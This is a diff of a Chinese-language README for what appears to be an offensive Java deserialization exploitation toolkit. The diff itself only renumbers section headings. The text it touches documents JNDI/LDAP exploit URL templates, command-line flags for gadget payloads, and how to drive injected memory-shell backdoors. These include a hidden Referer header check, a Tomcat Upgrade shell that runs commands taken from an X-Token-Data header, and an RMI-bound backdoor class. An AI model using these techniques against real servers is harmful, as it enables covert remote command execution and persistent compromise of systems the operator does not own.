@@ -238,11 +238,7 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MemShellClass]
 -y -g [Gadget] -p "[E-EX-MemShellClass]" 
 ```
 
-### 2.5 内存马的使用
-
-针对项目中一键打入的各种内存马，这里提供了通用的利用方式。
-
-#### 2.5.1 命令执行及后门类
+### 1.3.1 命令执行及后门类
 
 对于植入的内存马及恶意逻辑，首先为了隐藏内存马，通过逻辑进行了判断，需要在请求 Header 中添加 `Referer: https://QI4L.cn/ `，其次执行不同的逻辑：
 这个校验的 header 头部和值可以通过 `-hk "Referer" -hv "https://QI4L.cn/"` 来进行自定义指定。
@@ -265,7 +261,7 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MemShellClass]
 
 7. 如果是 <font color="orange"> Tomcat Upgrade </font> 内存马，需要指定 `Connection: Upgrade` 以及 `Upgrade: version.txt`，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将结果放回 response 中回显，可以使用 `-u "/aaa" -ch "testecho"` 来指定。
 
-#### 2.5.3 RMI 内存马
+### 1.3.2 RMI 内存马
 
 对于 RMIBindTemplate
 是在目标服务器上的指定端口启动注册中心（如果没有），并向其中绑定恶意的后门类，配合 `exploit.org.qi.ysuserial.RMIBindExploit`
